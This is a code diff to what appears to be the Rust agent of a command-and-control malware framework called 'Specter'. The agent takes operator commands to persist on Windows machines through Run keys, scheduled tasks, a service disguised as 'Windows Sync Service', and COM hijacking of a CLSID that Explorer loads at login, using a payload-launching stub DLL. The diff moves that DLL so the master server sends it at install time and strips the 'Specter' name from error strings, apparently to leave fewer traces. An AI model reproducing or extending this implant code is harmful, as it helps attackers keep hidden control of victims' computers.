@@ -41,7 +41,7 @@ impl TryFrom<u32> for SpecterPersistMethod {
             5 => Ok(Self::ScheduledTaskSystem),
             6 => Ok(Self::Service),
             7 => Ok(Self::ComHijack),
-            _ => Err("unknown Specter persist method"),
+            _ => Err("unknown persist method"),
         }
     }
 }
@@ -78,10 +78,8 @@ const SPECTER_SERVICE_DISPLAY_NAME: &str = "Windows Sync Service";
 /// Explorer 在用户登录后会创建该对象，因此 HKCU 下的同名 CLSID 覆盖会在登录后生效。
 const COM_HIJACK_CLSID: &str = "{42aedc87-2188-41fd-b9a3-0c966feabec1}";
 
-/// 嵌进 Specter 的 COM stub DLL：编译一次、永久携带，操作员不需要编任何东西。
-/// 源在 `agent/specter/com-stub`，产物拷到 `agent/specter/assets/com_stub.dll`。
-/// 它只做两件事：从 `com_stub.ini` 拉起载荷、把 COM 调用转发给系统原实现。
-pub(super) const COM_STUB_DLL_BYTES: &[u8] = include_bytes!("../../assets/com_stub.dll");
+// COM stub DLL 由 master 在安装 COM 劫持时随 Persist 指令下发（不再内嵌在 agent 中）。
+// 源在 `agent/specter/com-stub`；master 侧资产在 `app/assets/com_stub.dll`。
 
 /// stub DLL 落盘文件名。`InprocServer32` 只能指向 DLL，这是 COM 规范，不能改成 exe。
 pub(super) const COM_STUB_DLL_FILE_NAME: &str = "winstub.dll";
@@ -168,14 +166,14 @@ pub(super) fn handle_persist(payload: &[u8]) -> DispatchResult {
     let method = match SpecterPersistMethod::try_from(method_raw) {
         Ok(v) => v,
         Err(_) => {
-            return error_output_response(&format!("unknown Specter persist method {method_raw}"));
+            return error_output_response(&format!("unknown persist method {method_raw}"));
         }
     };
 
     let op = match PhantomPersistOp::try_from(op_raw) {
         Ok(v) => v,
         Err(_) => {
-            return error_output_response(&format!("unknown Specter persist operation {op_raw}"));
+            return error_output_response(&format!("unknown persist operation {op_raw}"));
         }
     };
 
@@ -184,9 +182,7 @@ pub(super) fn handle_persist(payload: &[u8]) -> DispatchResult {
             Ok(bytes) => {
                 let text = String::from_utf8_lossy(&bytes).trim().to_string();
                 if text.is_empty() {
-                    return error_output_response(
-                        "Specter persist install command cannot be empty",
-                    );
+                    return error_output_response("persist install command cannot be empty");
                 }
                 text
             }
@@ -200,6 +196,22 @@ pub(super) fn handle_persist(payload: &[u8]) -> DispatchResult {
         PhantomPersistOp::Remove => String::new(),
     };
 
+    // COM 劫持（method 7）安装：master 在 command 之后追加 `[len u32][stub dll bytes]`。
+    let com_stub: Vec<u8> = if matches!(method, SpecterPersistMethod::ComHijack)
+        && matches!(op, PhantomPersistOp::Install)
+    {
+        match parse_bytes_le(payload, &mut offset) {
+            Ok(bytes) if !bytes.is_empty() => bytes,
+            _ => {
+                return error_output_response(
+                    "COM hijack install missing stub DLL (expected from master)",
+                );
+            }
+        }
+    } else {
+        Vec::new()
+    };
+
     let result = match method {
         SpecterPersistMethod::RegistryRunKey => persist_registry_run_key(op, &command),
         SpecterPersistMethod::StartupFolder => persist_startup_folder(op, &command),
@@ -211,7 +223,7 @@ pub(super) fn handle_persist(payload: &[u8]) -> DispatchResult {
             persist_scheduled_task(op, &command, ScheduledTaskScope::System)
         }
         SpecterPersistMethod::Service => persist_service(op, &command),
-        SpecterPersistMethod::ComHijack => persist_com_hijack(op, &command),
+        SpecterPersistMethod::ComHijack => persist_com_hijack(op, &command, &com_stub),
     };
 
     match result {
@@ -963,8 +975,15 @@ fn persist_service_impl(op: PhantomPersistOp, command: &str) -> Result<String, S
 
 // ─── COM 劫持持久化 ──────────────────────────────────────────────────────
 
-pub(super) fn persist_com_hijack(op: PhantomPersistOp, command: &str) -> Result<String, String> {
-    match persist_com_hijack_impl(op, command) {
+pub(super) fn persist_com_hijack(
+    op: PhantomPersistOp,
+    command: &str,
+    stub_dll: &[u8],
+) -> Result<String, String> {
+    if matches!(op, PhantomPersistOp::Install) && (stub_dll.len() < 2 || &stub_dll[..2] != b"MZ") {
+        return Err("COM hijack persistence failed: stub DLL missing or not a PE".to_owned());
+    }
+    match persist_com_hijack_impl(op, command, stub_dll) {
         Ok(message) => Ok(message),
         Err(message) => Err(format!("COM hijack persistence failed: {message}")),
     }
@@ -990,6 +1009,7 @@ fn persist_com_hijack_stub(
     scriptlet_path: &Path,
     op: PhantomPersistOp,
     command: &str,
+    stub_dll: &[u8],
 ) -> Result<String, String> {
     match op {
         PhantomPersistOp::Install => {
@@ -998,7 +1018,7 @@ fn persist_com_hijack_stub(
                 std::fs::create_dir_all(parent)
                     .map_err(|e| format!("create {}: {e}", parent.display()))?;
             }
-            std::fs::write(dll_path, COM_STUB_DLL_BYTES)
+            std::fs::write(dll_path, stub_dll)
                 .map_err(|e| format!("write {}: {e}", dll_path.display()))?;
             write_text_file(ini_path, &ini_contents)?;
             let record = format!(
@@ -1110,7 +1130,11 @@ fn remove_registry_tree(
 }
 
 #[cfg(windows)]
-fn persist_com_hijack_impl(op: PhantomPersistOp, command: &str) -> Result<String, String> {
+fn persist_com_hijack_impl(
+    op: PhantomPersistOp,
+    command: &str,
+    stub_dll: &[u8],
+) -> Result<String, String> {
     #[cfg(test)]
     if let Some(paths) = test_persist_paths_override() {
         return persist_com_hijack_stub(
@@ -1120,6 +1144,7 @@ fn persist_com_hijack_impl(op: PhantomPersistOp, command: &str) -> Result<String
             &paths.com_scriptlet,
             op,
             command,
+            stub_dll,
         );
     }
 
@@ -1137,7 +1162,7 @@ fn persist_com_hijack_impl(op: PhantomPersistOp, command: &str) -> Result<String
                 std::fs::create_dir_all(parent)
                     .map_err(|e| format!("create {}: {e}", parent.display()))?;
             }
-            std::fs::write(&paths.com_stub_dll, COM_STUB_DLL_BYTES)
+            std::fs::write(&paths.com_stub_dll, stub_dll)
                 .map_err(|e| format!("write {}: {e}", paths.com_stub_dll.display()))?;
             write_text_file(&paths.com_stub_ini, &ini_contents)?;
 
@@ -1177,7 +1202,11 @@ fn persist_com_hijack_impl(op: PhantomPersistOp, command: &str) -> Result<String
 }
 
 #[cfg(not(windows))]
-fn persist_com_hijack_impl(op: PhantomPersistOp, command: &str) -> Result<String, String> {
+fn persist_com_hijack_impl(
+    op: PhantomPersistOp,
+    command: &str,
+    stub_dll: &[u8],
+) -> Result<String, String> {
     #[cfg(test)]
     if let Some(paths) = test_persist_paths_override() {
         return persist_com_hijack_stub(
@@ -1187,9 +1216,10 @@ fn persist_com_hijack_impl(op: PhantomPersistOp, command: &str) -> Result<String
             &paths.com_scriptlet,
             op,
             command,
+            stub_dll,
         );
     }
-    let _ = (op, command);
+    let _ = (op, command, stub_dll);
     Err("CommandPersist is only available on Windows builds".to_string())
 }
 
